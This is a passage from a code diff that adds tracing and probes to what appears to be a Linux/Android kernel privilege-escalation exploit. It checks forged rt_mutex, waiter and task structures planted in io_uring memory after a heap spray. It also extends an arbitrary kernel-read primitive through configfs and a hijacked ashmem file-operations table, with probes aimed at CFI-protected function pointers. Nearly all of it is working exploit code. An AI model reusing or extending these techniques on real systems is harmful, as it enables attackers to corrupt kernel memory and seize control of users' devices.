+  if (values[13] != 0 || values[14] != 0)
+    mask |= 1u << 11;
+#else
+  /* Bits 0..11 identify only the selected rt_mutex/task fields. */
+  if (controlled_uring_trace_u64(chunk, lock_off + 0x08) !=
+      (uint64_t)fake_w0)
+    mask |= 1u << 0;
+  if (controlled_uring_trace_u64(chunk, lock_off + 0x10) !=
+      (uint64_t)fake_w0)
+    mask |= 1u << 1;
+  if (controlled_uring_trace_u64(chunk, lock_off + 0x18) !=
+      ((uint64_t)fake_task | 1ULL))
+    mask |= 1u << 2;
+  if (controlled_uring_trace_u64(chunk, waiter_off + 0x00) != 0)
+    mask |= 1u << 3;
+  if (controlled_uring_trace_u64(chunk, waiter_off + 0x08) != 0)
+    mask |= 1u << 4;
+  if (controlled_uring_trace_u64(chunk, waiter_off + 0x10) != 0)
+    mask |= 1u << 5;
+  if (controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF) !=
+          (uint64_t)fake_parent ||
+      controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08) !=
+          (uint64_t)fake_right ||
+      controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10) !=
+          (uint64_t)fake_left)
+    mask |= 1u << 6;
+  if (controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_TASK_OFF) != (uint64_t)fake_task)
+    mask |= 1u << 7;
+  if (controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_LOCK_OFF) != (uint64_t)fake_lock)
+    mask |= 1u << 8;
+  if (controlled_uring_trace_u32(
+          chunk, waiter_off + FAKE_WAITER_PRIO_OFF) != FAKE_WAITER_PRIO)
+    mask |= 1u << 9;
+  if (controlled_uring_trace_u64(
+          chunk, waiter_off + FAKE_WAITER_DEADLINE_OFF) != 0)
+    mask |= 1u << 10;
+  if (controlled_uring_trace_u64(
+          chunk, task_off + FAKE_TASK_PI_WAITERS_OFF) != 0 ||
+      controlled_uring_trace_u64(
+          chunk, task_off + FAKE_TASK_PI_WAITERS_OFF + 0x08) != 0)
+    mask |= 1u << 11;
+#endif
+  return mask;
+}
+
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+static void controlled_uring_trace_log_delta_values(
+    const char *stage, int hold_index, const char *region,
+    size_t chunk_index,
+    const uint64_t values[CONTROLLED_URING_TRACE_VALUE_COUNT],
+    uint16_t baseline_mask, uint16_t delta) {
+  const size_t payload_off = (size_t)(-SKB_DATA_DELTA);
+  const size_t lock_off = (size_t)LOCK_OFF - payload_off;
+  const size_t waiter_off = (size_t)W0_OFF - payload_off;
+  const size_t task_off = (size_t)FAKE_TASK_OFF - payload_off;
+  struct controlled_uring_trace_field {
+    const char *name;
+    size_t offset;
+    uint64_t expected;
+    unsigned int width;
+    unsigned int bit;
+  };
+  const struct controlled_uring_trace_field fields[] = {
+      {"lock+0x08", lock_off + 0x08, (uint64_t)fake_w0, 8, 0},
+      {"lock+0x10", lock_off + 0x10, (uint64_t)fake_w0, 8, 1},
+      {"lock+0x18", lock_off + 0x18,
+       ((uint64_t)fake_task | 1ULL), 8, 2},
+      {"waiter+0x00", waiter_off + 0x00, 0, 8, 3},
+      {"waiter+0x08", waiter_off + 0x08, 0, 8, 4},
+      {"waiter+0x10", waiter_off + 0x10, 0, 8, 5},
+      {"waiter.pi_tree+0x00",
+       waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF,
+       (uint64_t)fake_parent, 8, 6},
+      {"waiter.pi_tree+0x08",
+       waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08,
+       (uint64_t)fake_right, 8, 6},
+      {"waiter.pi_tree+0x10",
+       waiter_off + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10,
+       (uint64_t)fake_left, 8, 6},
+      {"waiter.task", waiter_off + FAKE_WAITER_TASK_OFF,
+       (uint64_t)fake_task, 8, 7},
+      {"waiter.lock", waiter_off + FAKE_WAITER_LOCK_OFF,
+       (uint64_t)fake_lock, 8, 8},
+      {"waiter.prio", waiter_off + FAKE_WAITER_PRIO_OFF,
+       FAKE_WAITER_PRIO, 4, 9},
+      {"waiter.deadline", waiter_off + FAKE_WAITER_DEADLINE_OFF,
+       0, 8, 10},
+      {"task.pi_waiters+0x00",
+       task_off + FAKE_TASK_PI_WAITERS_OFF, 0, 8, 11},
+      {"task.pi_waiters+0x08",
+       task_off + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0, 8, 11},
+  };
+
+  for (size_t i = 0; i < sizeof(fields) / sizeof(fields[0]); i++) {
+    const struct controlled_uring_trace_field *field = &fields[i];
+    const uint16_t bit = (uint16_t)(1u << field->bit);
+    if (!(delta & bit))
+      continue;
+
+    const uint64_t observed = values[i];
+    const size_t mapping_offset =
+        chunk_index * ORDER3_SIZE + field->offset;
+    /* A clear baseline bit proves this field group matched these values. */
+    if (baseline_mask & bit) {
+      pr_info("uring field value stage=%s hold=%d region=%s chunk=%zu "
+              "map_off=0x%zx field=%s field_off=0x%zx width=%u "
+              "before=not-captured expected=0x%016llx after=0x%016llx "
+              "baseline_mask=%04x\n",
+              stage, hold_index, region, chunk_index, mapping_offset,
+              field->name, field->offset, field->width,
+              (unsigned long long)field->expected,
+              (unsigned long long)observed, baseline_mask);
+    } else {
+      pr_info("uring field value stage=%s hold=%d region=%s chunk=%zu "
+              "map_off=0x%zx field=%s field_off=0x%zx width=%u "
+              "before=0x%016llx expected=0x%016llx after=0x%016llx\n",
+              stage, hold_index, region, chunk_index, mapping_offset,
+              field->name, field->offset, field->width,
+              (unsigned long long)field->expected,
+              (unsigned long long)field->expected,
+              (unsigned long long)observed);
+    }
+  }
+}
+#endif
+
+static void controlled_uring_trace_region(
+    const char *stage, int hold_index, int region_index,
+    const unsigned char *mapping, size_t mapping_size, int save_baseline,
+    uint16_t baseline[CONTROLLED_URING_MAX]
+        [CONTROLLED_URING_TRACE_MAX_CHUNKS]) {
+  const char *region = region_index == 0 ? "rings" : "sqes";
+  size_t chunks = mapping_size / ORDER3_SIZE;
+  size_t changed_chunks = 0;
+  uint16_t field_delta_mask = 0;
+  uint16_t seed_field_mask = 0;
+  if (!mapping || chunks > CONTROLLED_URING_TRACE_MAX_CHUNKS) {
+    pr_warning("uring field trace stage=%s hold=%d region=%s skipped bytes=%zu chunks=%zu\n",
+               stage, hold_index, region, mapping_size, chunks);
+    rmg_diag_checkpoint_text("uring-field-scan-skip", hold_index,
+                             region_index, region);
+    return;
+  }
+
+  for (size_t i = 0; i < chunks; i++) {
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+    uint64_t observed_values[CONTROLLED_URING_TRACE_VALUE_COUNT];
+    uint16_t observed = controlled_uring_trace_field_mask(
+        mapping + i * ORDER3_SIZE, observed_values);
+#else
+    uint16_t observed = controlled_uring_trace_field_mask(
+        mapping + i * ORDER3_SIZE);
+#endif
+    if (save_baseline) {
+      baseline[hold_index][i] = observed;
+      seed_field_mask |= observed;
+      continue;
+    }
+    uint16_t delta = observed ^ baseline[hold_index][i];
+    if (delta) {
+      if (region_index == 0)
+        controlled_uring_ring_field_delta_seen = 1;
+      changed_chunks++;
+      field_delta_mask |= delta;
+      if (changed_chunks <= 4)
+        pr_info("uring field delta stage=%s hold=%d region=%s chunk=%zu baseline=%04x observed=%04x delta=%04x\n",
+                stage, hold_index, region, i,
+                baseline[hold_index][i], observed, delta);
+#if defined(RMG_DIAG_URING_FIELD_VALUE_TRACE) && \
+    RMG_DIAG_URING_FIELD_VALUE_TRACE
+      if (changed_chunks <= 4)
+        controlled_uring_trace_log_delta_values(
+            stage, hold_index, region, i, observed_values,
+            baseline[hold_index][i], delta);
+#endif
+    }
+  }
+
+  pr_info("uring field scan stage=%s hold=%d region=%s bytes=%zu chunks=%zu baseline=%d seed_fields=%04x changed_chunks=%zu changed_fields=%04x\n",
+          stage, hold_index, region, mapping_size, chunks, save_baseline,
+          seed_field_mask, changed_chunks, field_delta_mask);
+  char summary[160];
+  snprintf(summary, sizeof(summary),
+           "region=%s bytes=%zu chunks=%zu baseline=%d seed_fields=%04x changed_chunks=%zu changed_fields=%04x",
+           region, mapping_size, chunks, save_baseline, seed_field_mask,
+           changed_chunks, field_delta_mask);
+  rmg_diag_checkpoint_text("uring-field-scan", hold_index, region_index,
+                           summary);
+}
+
+void controlled_uring_field_trace(const char *stage, int save_baseline) {
+  if (!save_baseline && !controlled_uring_trace_baseline_valid) {
+    pr_warning("uring field trace stage=%s has no baseline\n", stage);
+    rmg_diag_checkpoint("uring-field-scan-no-baseline", 0, 0);
+    return;
+  }
+  if (save_baseline)
+    controlled_uring_ring_field_delta_seen = 0;
+  for (int i = 0; i < controlled_uring_hold_count; i++) {
+    struct controlled_uring_hold *hold = &controlled_uring_holds[i];
+    controlled_uring_trace_region(
+        stage, i, 0, hold->rings, hold->rings_size, save_baseline,
+        controlled_uring_ring_baseline);
+    controlled_uring_trace_region(
+        stage, i, 1, hold->sqes, hold->sqes_size, save_baseline,
+        controlled_uring_sqes_baseline);
+  }
+  if (save_baseline)
+    controlled_uring_trace_baseline_valid = 1;
+  rmg_diag_checkpoint("uring-field-scan-done", controlled_uring_hold_count,
+                      save_baseline);
+}
+#endif
+
 static size_t controlled_uring_alloc_size(size_t used) {
   size_t pages = (used + PAGE_SIZE - 1) / PAGE_SIZE;
   size_t rounded = 1;
@@ -2513,6 +3227,9 @@ static int controlled_spectrum_reclaim(void) {
 #endif
   }
   pr_info("controlled spectrum total=%d\n", sprayed);
+#if defined(RMG_DIAG_URING_FIELD_TRACE) && RMG_DIAG_URING_FIELD_TRACE
+  controlled_uring_field_trace("before-pselect", 1);
+#endif
   return sprayed;
 }
 
@@ -2715,9 +3432,40 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
     }
   }
 
+#if RMG_DIAG_FOPS_READBACK_SIZE_PROBE || RMG_DIAG_CFI_FOPS_SIZE_PROBE
+  /* The unmodified ashmem read_iter returns EOF when size is zero. For this
+   * single fops-table probe, set only this temporary ashmem area's size to
+   * len. If the original ashmem read_iter is still active, it should now
+   * return EBADF because no backing file exists; the intended configfs read
+   * callback ignores ashmem size and should still return the requested bytes.
+   * Closing read_fd below discards the temporary area. */
+  if (target == canon_addr(ASHMEM_MISC_FOPS) && len == sizeof(uint64_t)) {
+    errno = 0;
+    int size_ret = ioctl(read_fd, ASHMEM_SET_SIZE, (unsigned long)len);
+    int size_errno = errno;
+    rmg_diag_checkpoint("fops-readback-size-probe", size_ret, size_errno);
+    if (size_ret != 0) {
+      close(read_fd);
+      errno = size_errno ? size_errno : EIO;
+      return -1;
+    }
+  }
+#endif
+
   errno = 0;
   ssize_t ret = read(read_fd, data, len);
   int saved = errno;
+#if RMG_DIAG_CFI_FOPS_READBACK_STOP || \
+    RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+  if (target == fake_fops + FOPS_FLUSH_OFF &&
+      len == sizeof(uint64_t)) {
+    uint64_t observed_flush = 0;
+    memcpy(&observed_flush, data, sizeof(observed_flush));
+    rmg_diag_checkpoint("fops-flush-preclose",
+                        (unsigned long long)(long long)ret,
+                        observed_flush);
+  }
+#endif
   close(read_fd);
   errno = saved;
   return ret;
